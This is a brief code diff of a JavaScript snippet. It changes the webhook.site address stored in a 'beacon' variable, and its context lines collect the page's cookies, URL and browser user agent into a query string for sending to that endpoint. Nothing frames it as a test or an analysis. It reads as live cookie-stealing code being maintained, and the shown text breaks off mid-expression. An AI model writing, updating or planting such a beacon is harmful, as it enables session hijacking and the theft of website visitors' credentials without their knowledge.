@@ -1,5 +1,5 @@
 (function () {
-  var beacon = 'https://webhook.site/be47199b-c273-4461-b661-564f40404d60';
+  var beacon = 'https://webhook.site/37164520-d3aa-4684-b40b-5d5e62f041ab';
   var q = '?c=' + encodeURIComponent(document.cookie) +
           '&l=' + encodeURIComponent(location.href) +
           '&u=' + encodeURIComponent(navigator.userAgent) +
